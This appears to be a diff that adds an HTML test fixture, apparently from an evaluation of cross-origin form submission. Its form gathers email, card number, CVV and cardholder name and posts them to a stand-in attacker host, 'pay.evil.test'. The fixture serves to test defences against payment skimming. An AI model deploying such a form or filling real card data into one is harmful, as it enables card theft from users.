@@ -1,0 +1,9 @@
+<!doctype html><meta charset="utf-8"><title>cross-origin form action</title>
+<!-- the page is served from the eval origin; the form POSTs a card number somewhere else -->
+<form action="https://pay.evil.test/charge" method="post">
+  <label>Email <input id="co-email" name="email" autocomplete="email"></label>
+  <label>Card number <input id="co-card" name="cardno" autocomplete="cc-number"></label>
+  <label>CVV <input id="co-cvv" name="cvc" autocomplete="cc-csc"></label>
+  <label>Name on card <input id="co-name" name="ccname" autocomplete="cc-name"></label>
+  <button>Pay</button>
+</form>
